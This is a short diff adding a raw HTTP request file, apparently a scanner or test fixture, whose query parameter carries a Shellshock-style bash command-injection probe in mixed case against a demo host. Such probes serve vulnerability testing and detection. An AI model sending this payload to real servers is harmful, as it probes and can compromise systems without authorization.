@@ -1,0 +1,4 @@
+GET /a?s=()%20{%20:;};%20eChO%20vUlNeRaBlE HTTP/1.1
+Host: demo.example.com
+Connection: close
+
